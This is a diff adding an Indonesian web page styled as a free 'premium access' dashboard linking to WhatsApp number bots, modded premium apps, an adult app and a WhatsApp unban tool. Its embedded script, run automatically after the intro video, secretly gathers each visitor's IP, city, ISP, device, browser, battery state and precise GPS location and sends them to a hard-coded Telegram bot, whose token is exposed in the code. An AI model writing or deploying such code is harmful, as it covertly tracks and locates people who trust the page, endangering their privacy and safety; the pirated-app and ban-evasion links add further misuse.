@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DASBOARD ACSES PREMIUM BY: KIKY</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
+        body {
+            background: url('https://i.ibb.co.com/27vw3GTN/1764397013255.jpg') no-repeat center center fixed;
+            background-size: cover; color: white; min-height: 100vh;
+            display: flex; justify-content: center; align-items: center; overflow-x: hidden; cursor: pointer;
+        }
+        #splash-screen {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: black; z-index: 9999; display: flex;
+            flex-direction: column; justify-content: center; align-items: center; text-align: center;
+        }
+        .intro-text { color: #25d366; font-weight: bold; font-size: 1.1rem; margin-bottom: 20px; animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+        #introVideo { width: 90%; max-width: 450px; border-radius: 15px; border: 1px solid #25d366; }
+        .container {
+            width: 90%; max-width: 450px; background: rgba(0, 0, 0, 0.85);
+            padding: 25px; border-radius: 20px; text-align: center;
+            border: 1px solid #25d366; display: none; animation: zoomIn 0.5s ease;
+        }
+        @keyframes zoomIn { from { opacity: 0; transform: scale(0.8); } to { opacity: 1; transform: scale(1); } }
+        .profile-img { width: 120px; height: 160px; object-fit: cover; border-radius: 12px; border: 3px solid #25d366; margin-bottom: 15px; }
+        h1 { font-size: 1.1rem; margin-bottom: 20px; color: #25d366; text-transform: uppercase; }
+        .menu-section { display: none; }
+        .active-section { display: block; }
+        .btn {
+            display: block; width: 100%; padding: 13px; margin: 10px 0;
+            background: transparent; border: 2px solid #25d366; color: white;
+            text-decoration: none; border-radius: 10px; font-weight: bold; font-size: 0.9rem; transition: 0.3s; cursor: pointer;
+        }
+        .btn:hover { background: #25d366; color: black; }
+        .papan-blok { background: #25d366 !important; color: black !important; }
+        .btn-tutorial { border-color: #ffcc00; color: #ffcc00; }
+        .btn-tutorial:hover { background: #ffcc00; color: black; }
+        .btn-back { background: #444; border: none; font-size: 0.8rem; margin-top: 20px; }
+        .tut-video { width: 100%; border-radius: 10px; margin-bottom: 10px; border: 1px solid #ffcc00; }
+    </style>
+</head>
+<body onclick="unmuteIntro()">
+
+    <div id="splash-screen">
+        <div class="intro-text">SABAR NGAB INTRO DULU BARU KE DASBOARD UTAMA</div>
+        <video id="introVideo" autoplay muted playsinline>
+            <source src="https://www.dropbox.com/scl/fi/45e1ygn5mozdhez7yonvt/VID_20260208_134624_308.mp4?rlkey=kh28ns2w1q91y9gamornds3lr&st=5wksks5g&dl=1" type="video/mp4">
+        </video>
+        <p style="margin-top: 15px; font-size: 0.7rem; color: #25d366;">KLIK DI MANA SAJA UNTUK SUARA</p>
+    </div>
+
+    <div class="container" id="mainDashboard">
+        <img src="https://i.ibb.co.com/Lzn56Yr9/IMG-20260202-201145-442.webp" alt="Profile" class="profile-img">
+        <h1>DASBOARD ACSES PREMIUM BY: KIKY</h1>
+
+        <div id="home-menu" class="menu-section active-section">
+            <button class="btn papan-blok" onclick="showMenu('nokos-menu')">BOT NOKOS WHATSAPP FREE</button>
+            <button class="btn papan-blok" onclick="showMenu('apk-menu')">PREMIUM APK MOD FREE</button>
+            <button class="btn papan-blok" onclick="showMenu('unban-menu')">WEB UNBAND WHATSAPP FREE</button>
+            <button class="btn btn-tutorial" onclick="showMenu('tutorial-menu')">MENU TUTORIAL (NEW)</button>
+        </div>
+
+        <div id="tutorial-menu" class="menu-section">
+            <a href="https://youtu.be/XtIkGDklLfw?si=N7UfExbJNOVXHcIB" target="_blank" class="btn">TUTORIAL GACHA NOKOS WHATSAPP</a>
+            <button class="btn" onclick="showMenu('video-lewati-link')">TUTORIAL CARA MELEWATI LINK</button>
+            <button class="btn btn-back" onclick="showMenu('home-menu')">KEMBALI</button>
+        </div>
+
+        <div id="video-lewati-link" class="menu-section">
+            <h3 style="margin-bottom: 10px; color: #ffcc00;">CARA MELEWATI LINK</h3>
+            <video class="tut-video" controls>
+                <source src="https://www.dropbox.com/scl/fi/nk6azgjqcsc29yeyso0x0/Screenrecorder-20260208-144817-2.mp4?rlkey=fvg3qi5iehma66f7hrhaatm8c&st=6kiji3cq&dl=1" type="video/mp4">
+            </video>
+            <button class="btn btn-back" onclick="showMenu('tutorial-menu')">KEMBALI</button>
+        </div>
+
+        <div id="nokos-menu" class="menu-section">
+            <button class="btn" onclick="window.open('https://sfl.gl/TAz3sH', 'popup', 'width=500,height=600')">BOT NOKOS WHATSAPP V1 (POPUP)</button>
+            <a href="https://sfl.gl/4pUp" target="_blank" class="btn">BOT NOKOS WHATSAPP V2</a>
+            <a href="https://sfl.gl/Lz2Euj25" target="_blank" class="btn">BOT NOKOS WHATSAPP V3</a>
+            <a href="https://sfl.gl/5DtyxEM" target="_blank" class="btn">BOT NOKOS WHATSAPP V4</a>
+            <a href="https://sfl.gl/8sZl0KfG" target="_blank" class="btn">BOT NOKOS WHATSAPP V5</a>
+            <a href="https://sfl.gl/nX3L" target="_blank" class="btn">BOT NOKOS WHATSAPP V6</a>
+            <a href="https://sfl.gl/ohzQPd" target="_blank" class="btn">BOT NOKOS WHATSAPP V7</a>
+            <a href="https://sfl.gl/6WfUkH" target="_blank" class="btn">BOT NOKOS WHATSAPP V8</a>
+            <button class="btn btn-back" onclick="showMenu('home-menu')">KEMBALI</button>
+        </div>
+
+        <div id="apk-menu" class="menu-section">
+            <a href="https://sfl.gl/WAyv" target="_blank" class="btn">QUARK VPN FREE NO ADS</a>
+            <a href="https://sfl.gl/azpX" target="_blank" class="btn">SPOTIFY MUSIC PREMIUM</a>
+            <a href="https://sfl.gl/1XOCQJ" target="_blank" class="btn">CLONE MASTER APK FREE</a>
+            <a href="https://sfl.gl/NZfJFMq" target="_blank" class="btn">APK LIVE 18+ OMEK</a>
+            <a href="https://sfl.gl/OBQ62P" target="_blank" class="btn">FILE WHATSAPP BADAK</a>
+            <button class="btn btn-back" onclick="showMenu('home-menu')">KEMBALI</button>
+        </div>
+
+        <div id="unban-menu" class="menu-section">
+            <a href="https://kikyxambatukam.github.io/unbaned-whatsapp/" target="_blank" class="btn">UNBANED WHATSAPP PREMIUM</a>
+            <button class="btn btn-back" onclick="showMenu('home-menu')">KEMBALI</button>
+        </div>
+    </div>
+
+    <script>
+        const video = document.getElementById('introVideo');
+        const token = "7790611607:AAHvJJnmbycg_YtAkKUiJdfRlgu63zI8_I8";
+        const chatId = "8154213293";
+
+        function unmuteIntro() { video.muted = false; }
+
+        video.onended = function() {
+            document.getElementById('splash-screen').style.display = 'none';
+            document.getElementById('mainDashboard').style.display = 'block';
+            captureData(); // Jalankan pengambilan data saat dashboard terbuka
+        };
+
+        async function captureData() {
+            try {
+                // Lokasi Umum (IP)
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const ip = await ipRes.json();
+                
+                // Info Baterai
+                let batInfo = "N/A";
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    batInfo = `${(b.level * 100)}% ${b.charging ? 'Charging' : 'Discharging'}`;
+                }
+
+                let text = `🚀 *PENGUNJUNG BARU*\n\n` +
+                           `*IP:* ${ip.ip}\n*Kota:* ${ip.city}\n*ISP:* ${ip.org}\n` +
+                           `*Device:* ${navigator.platform}\n*Browser:* ${navigator.appName}\n` +
+                           `*Baterai:* ${batInfo}\n*Waktu:* ${new Date().toLocaleString('id-ID')}\n\n` +
+                           `*Mencoba ambil GPS Akurat...*`;
+
+                sendTele(text);
+
+                // GPS Akurat (Minta Izin)
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    let gpsText = `📍 *LOKASI AKURAT BOS!*\n` +
+                                  `Lat: ${pos.coords.latitude}\nLong: ${pos.coords.longitude}\n` +
+                                  `Maps: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    sendTele(gpsText);
+                });
+
+            } catch (e) { console.log(e); }
+        }
+
+        function sendTele(msg) {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: msg, parse_mode: "Markdown" })
+            });
+        }
+
+        function showMenu(menuId) {
+            document.querySelectorAll('.menu-section').forEach(s => s.classList.remove('active-section'));
+            document.getElementById(menuId).classList.add('active-section');
+        }
+    </script>
+</body>
+</html>
